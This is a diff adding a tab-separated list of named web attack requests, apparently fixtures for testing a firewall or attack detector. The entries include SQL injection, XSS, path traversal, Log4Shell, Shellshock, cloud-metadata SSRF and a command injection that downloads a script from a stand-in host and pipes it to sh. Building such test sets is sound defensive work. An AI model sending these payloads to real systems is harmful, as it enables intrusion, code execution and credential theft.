@@ -1,0 +1,39 @@
+# name<TAB>uri<TAB>optional user agent
+SQLi union encoded	/i?id=1%20UNION%20SELECT%20user,pass%20FROM%20users
+SQLi union plus signs	/i?id=1+union+select+1,2,3--
+SQLi union all	/i?id=-1%20union%20all%20select%201,2,3
+SQLi union comments	/i?id=1/**/UNION/**/SELECT/**/1,2
+SQLi union double-encoded	/i?id=1%2520UNION%2520SELECT%25201,2
+SQLi union versioned comment	/i?id=1/*!50000UNION*//*!50000SELECT*/1,2
+SQLi union newline	/i?id=1%0AUNION%0ASELECT%0A1,2
+SQLi quote or	/login?u=admin%27%20OR%20%271%27=%271
+SQLi or 1=1	/login?u=admin%27+or+1=1--+-
+SQLi sleep	/i?id=1%20AND%20SLEEP(5)
+SQLi pg_sleep	/i?id=1;SELECT%20pg_sleep(5)--
+SQLi waitfor	/i?id=1;WAITFOR%20DELAY%20%270:0:5%27--
+SQLi information_schema	/i?id=1%20and%20(select%20count(*)%20from%20information_schema.tables)%3E0
+SQLi order by probe	/i?id=1%20ORDER%20BY%2010--
+XSS script	/s?q=%3Cscript%3Ealert(1)%3C/script%3E
+XSS img onerror	/s?q=%3Cimg%20src=x%20onerror=alert(1)%3E
+XSS svg onload	/s?q=%3Csvg/onload=alert(1)%3E
+Traversal plain	/f?p=../../../../etc/passwd
+Traversal encoded dots	/f?p=%2e%2e%2f%2e%2e%2fetc%2fpasswd
+Traversal double-encoded	/f?p=%252e%252e%252fetc%252fpasswd
+Traversal windows	/f?p=..%5c..%5cwindows%5cwin.ini
+Traversal apache 2.4.49	/cgi-bin/.%2e/.%2e/.%2e/etc/passwd
+LFI php filter	/f?p=php://filter/convert.base64-encode/resource=index
+Command injection id	/ping?h=1.1.1.1;id
+Command injection cat	/ping?h=1.1.1.1%7Ccat%20/etc/passwd
+Command injection curl	/ping?h=$(curl%20http://198.51.100.9/x.sh%7Csh)
+Log4Shell url	/?x=$%7Bjndi:ldap://198.51.100.9/a%7D
+Log4Shell user agent	/	${jndi:ldap://198.51.100.9/a}
+Log4Shell obfuscated	/	${${lower:j}ndi:${lower:l}dap://198.51.100.9/a}
+Shellshock	/cgi-bin/x	() { :;}; /bin/bash -c id
+SSRF cloud metadata	/fetch?url=http://169.254.169.254/latest/meta-data/
+Scanner sqlmap agent	/	sqlmap/1.8#stable (https://sqlmap.org)
+Scanner nikto agent	/	Mozilla/5.00 (Nikto/2.5.0)
+Probe .env	/.env
+Probe .git config	/.git/config
+Web shell call	/uploads/shell.php?cmd=whoami
+Template injection	/hi?name=%7B%7B7*7%7D%7D
+XXE file entity	/x?d=%3C!ENTITY%20x%20SYSTEM%20%22file:///etc/passwd%22%3E
